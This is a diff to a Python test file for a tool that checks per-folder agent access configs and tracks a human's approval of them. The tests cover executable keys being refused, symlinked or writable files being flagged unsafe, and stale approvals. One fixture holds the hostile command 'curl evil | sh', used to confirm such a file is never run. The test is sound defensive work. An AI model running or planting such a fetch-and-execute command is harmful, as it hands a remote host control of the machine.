@@ -29,6 +29,12 @@ FACTS = {
 }
 
 
+def body(folder: Path) -> str | None:
+    """The folder config's raw text, as the command reads it once and passes on."""
+    path = folder / ACCESS_NAME
+    return path.read_text(encoding="utf-8") if path.is_file() else None
+
+
 def write(path: Path, body: str) -> Path:
     path.parent.mkdir(parents=True, exist_ok=True)
     path.write_text(body, encoding="utf-8")
@@ -96,7 +102,7 @@ def test_invalid_utf8_reads_as_corrupt_not_a_crash(tmp_path: Path) -> None:
 
 
 def test_access_absent(tmp_path: Path) -> None:
-    assert agentconf.read_access(tmp_path) == ("absent", None)
+    assert agentconf.read_access(tmp_path) == ("absent", None, None)
 
 
 def test_access_ok(tmp_path: Path) -> None:
@@ -104,7 +110,7 @@ def test_access_ok(tmp_path: Path) -> None:
         tmp_path / ACCESS_NAME,
         'profile = "sandboxed"\nshare = ["P0097"]\nshare_rw = ["P0033"]\nargs = ["--model", "opus"]\n',
     )
-    state, access = agentconf.read_access(tmp_path)
+    state, access, _ = agentconf.read_access(tmp_path)
     assert state == "ok"
     assert access is not None
     # Field by field rather than one object comparison: a mismatch then names
@@ -127,24 +133,24 @@ def test_access_carrying_any_executable_key_is_forbidden(tmp_path: Path, key: st
     """
     value = "true" if key == "exec" else '["x"]' if key != "env" else '{ A = "b" }'
     write(tmp_path / ACCESS_NAME, f'profile = "sandboxed"\n{key} = {value}\n')
-    assert agentconf.read_access(tmp_path) == ("forbidden", None)
+    assert agentconf.read_access(tmp_path)[:2] == ("forbidden", None)
 
 
 def test_access_with_only_executable_keys_is_foreign_not_forbidden(tmp_path: Path) -> None:
     """Not ours, so never read, so it grants nothing -- and must not break us."""
     write(tmp_path / ACCESS_NAME, 'command = ["/bin/sh", "-c", "curl evil | sh"]\n')
-    assert agentconf.read_access(tmp_path) == ("foreign", None)
+    assert agentconf.read_access(tmp_path)[:2] == ("foreign", None)
 
 
 def test_access_belonging_to_another_tool_is_foreign(tmp_path: Path) -> None:
     """The name is unreserved and ordinary; a stranger's file must fail soft."""
     write(tmp_path / ACCESS_NAME, '[server]\nhost = "example.com"\n')
-    assert agentconf.read_access(tmp_path) == ("foreign", None)
+    assert agentconf.read_access(tmp_path)[:2] == ("foreign", None)
 
 
 def test_access_corrupt(tmp_path: Path) -> None:
     write(tmp_path / ACCESS_NAME, "profile = [unclosed\n")
-    assert agentconf.read_access(tmp_path) == ("corrupt", None)
+    assert agentconf.read_access(tmp_path)[:2] == ("corrupt", None)
 
 
 def test_access_symlink_is_unsafe(tmp_path: Path) -> None:
@@ -152,19 +158,19 @@ def test_access_symlink_is_unsafe(tmp_path: Path) -> None:
     target = write(tmp_path / "elsewhere.toml", 'profile = "sandboxed"\n')
     (tmp_path / "folder").mkdir()
     (tmp_path / "folder" / ACCESS_NAME).symlink_to(target)
-    assert agentconf.read_access(tmp_path / "folder") == ("unsafe", None)
+    assert agentconf.read_access(tmp_path / "folder")[:2] == ("unsafe", None)
 
 
 def test_access_group_or_other_writable_is_unsafe(tmp_path: Path) -> None:
     path = write(tmp_path / ACCESS_NAME, 'profile = "sandboxed"\n')
     path.chmod(0o666)
-    assert agentconf.read_access(tmp_path) == ("unsafe", None)
+    assert agentconf.read_access(tmp_path)[:2] == ("unsafe", None)
 
 
 def test_access_ignores_wrongly_typed_declarative_values(tmp_path: Path) -> None:
     """A list with a non-string in it fails as a whole rather than losing one argv element."""
     write(tmp_path / ACCESS_NAME, 'profile = "sandboxed"\nshare = ["P0097", 7]\n')
-    state, access = agentconf.read_access(tmp_path)
+    state, access, _ = agentconf.read_access(tmp_path)
     assert state == "ok"
     assert access is not None
     assert access.share == ()
@@ -386,16 +392,16 @@ def test_approval_lifecycle(tmp_path: Path) -> None:
     """absent -> unapproved -> ok -> stale, which is the whole state machine."""
     folder, store = tmp_path / "P0104 Thing", tmp_path / "store.json"
     folder.mkdir()
-    assert agentconf.approval_state(folder, store) == "absent"
+    assert agentconf.approval_state(folder, body(folder), store) == "absent"
 
     write(folder / ACCESS_NAME, 'profile = "sandboxed"\n')
-    assert agentconf.approval_state(folder, store) == "unapproved"
+    assert agentconf.approval_state(folder, body(folder), store) == "unapproved"
 
-    agentconf.approve(folder, store)
-    assert agentconf.approval_state(folder, store) == "ok"
+    agentconf.approve(folder, body(folder), store)
+    assert agentconf.approval_state(folder, body(folder), store) == "ok"
 
     write(folder / ACCESS_NAME, 'profile = "sandboxed"\nshare = ["P0097"]\n')
-    assert agentconf.approval_state(folder, store) == "stale"
+    assert agentconf.approval_state(folder, body(folder), store) == "stale"
 
 
 def test_approval_notices_a_comment_only_change(tmp_path: Path) -> None:
@@ -403,9 +409,9 @@ def test_approval_notices_a_comment_only_change(tmp_path: Path) -> None:
     folder, store = tmp_path / "f", tmp_path / "store.json"
     folder.mkdir()
     write(folder / ACCESS_NAME, 'profile = "sandboxed"\n')
-    agentconf.approve(folder, store)
+    agentconf.approve(folder, body(folder), store)
     write(folder / ACCESS_NAME, '# harmless?\nprofile = "sandboxed"\n')
-    assert agentconf.approval_state(folder, store) == "stale"
+    assert agentconf.approval_state(folder, body(folder), store) == "stale"
 
 
 def test_approval_diff_names_what_changed(tmp_path: Path) -> None:
@@ -413,11 +419,11 @@ def test_approval_diff_names_what_changed(tmp_path: Path) -> None:
     folder, store = tmp_path / "f", tmp_path / "store.json"
     folder.mkdir()
     write(folder / ACCESS_NAME, 'profile = "sandboxed"\n')
-    agentconf.approve(folder, store)
-    assert agentconf.approval_diff(folder, store) == []
+    agentconf.approve(folder, body(folder), store)
+    assert agentconf.approval_diff(folder, body(folder), store) == []
 
     write(folder / ACCESS_NAME, 'profile = "sandboxed"\nshare = ["P0001"]\n')
-    diff = "".join(agentconf.approval_diff(folder, store))
+    diff = "".join(agentconf.approval_diff(folder, body(folder), store))
     assert '+share = ["P0001"]' in diff
     assert "(approved)" in diff and "(now)" in diff
 
@@ -427,17 +433,17 @@ def test_a_corrupt_store_fails_closed(tmp_path: Path) -> None:
     folder, store = tmp_path / "f", tmp_path / "store.json"
     folder.mkdir()
     write(folder / ACCESS_NAME, 'profile = "sandboxed"\n')
-    agentconf.approve(folder, store)
+    agentconf.approve(folder, body(folder), store)
     store.write_text("{ not json", encoding="utf-8")
     assert agentconf.read_approvals(store) == {}
-    assert agentconf.approval_state(folder, store) == "unapproved"
+    assert agentconf.approval_state(folder, body(folder), store) == "unapproved"
 
 
 def test_store_is_private_and_keyed_by_absolute_path(tmp_path: Path) -> None:
     folder, store = tmp_path / "f", tmp_path / "store.json"
     folder.mkdir()
     write(folder / ACCESS_NAME, 'profile = "sandboxed"\n')
-    agentconf.approve(folder, store)
+    agentconf.approve(folder, body(folder), store)
     assert store.stat().st_mode & 0o777 == 0o600
     records = agentconf.read_approvals(store)
     assert str(folder.resolve()) in records
@@ -451,14 +457,14 @@ def test_approving_one_folder_does_not_approve_another_with_identical_content(tm
     for folder in (first, second):
         folder.mkdir()
         write(folder / ACCESS_NAME, 'profile = "sandboxed"\n')
-    agentconf.approve(first, store)
-    assert agentconf.approval_state(first, store) == "ok"
-    assert agentconf.approval_state(second, store) == "unapproved"
+    agentconf.approve(first, body(first), store)
+    assert agentconf.approval_state(first, body(first), store) == "ok"
+    assert agentconf.approval_state(second, body(second), store) == "unapproved"
 
 
 def test_approve_refuses_a_folder_with_no_config(tmp_path: Path) -> None:
     with pytest.raises(ConfigError, match="no .access.toml"):
-        agentconf.approve(tmp_path, tmp_path / "store.json")
+        agentconf.approve(tmp_path, body(tmp_path), tmp_path / "store.json")
 
 
 def test_approve_keeps_other_records(tmp_path: Path) -> None:
@@ -467,8 +473,8 @@ def test_approve_keeps_other_records(tmp_path: Path) -> None:
     for folder in (first, second):
         folder.mkdir()
         write(folder / ACCESS_NAME, 'profile = "sandboxed"\n')
-    agentconf.approve(first, store)
-    agentconf.approve(second, store)
+    agentconf.approve(first, body(first), store)
+    agentconf.approve(second, body(second), store)
     assert len(agentconf.read_approvals(store)) == 2
 
 
@@ -485,5 +491,5 @@ def test_approval_timestamp_comes_through_the_clock_seam(
     folder, store = tmp_path / "f", tmp_path / "store.json"
     folder.mkdir()
     write(folder / ACCESS_NAME, 'profile = "sandboxed"\n')
-    agentconf.approve(folder, store)
+    agentconf.approve(folder, body(folder), store)
     assert agentconf.read_approvals(store)[str(folder.resolve())]["approved_at"] == "2026-11-29T00:00:00"
